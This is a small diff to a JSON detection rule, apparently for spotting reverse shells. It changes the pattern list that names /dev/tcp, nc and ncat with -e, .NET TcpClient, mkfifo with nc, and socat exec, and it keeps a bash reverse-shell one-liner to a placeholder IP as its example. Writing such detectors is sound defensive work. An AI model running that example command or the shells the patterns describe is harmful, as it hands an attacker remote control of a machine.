@@ -7,7 +7,7 @@
   "example": "bash -i >& /dev/tcp/203.0.113.5/4444 0>&1",
   "find": [
     {
-      "text": ["/dev/tcp/", "nc ... -e ", "ncat ... -e ", "nc ... -c ", "net.sockets.tcpclient", "sockets.tcpclient", "mkfifo ... nc", "socat ... exec"]
+      "text": ["/dev/tcp/", "nc .. -e ", "ncat .. -e ", "nc .. -c ", "net.sockets.tcpclient", "sockets.tcpclient", "mkfifo ... nc", "socat ... exec"]
     }
   ]
 }
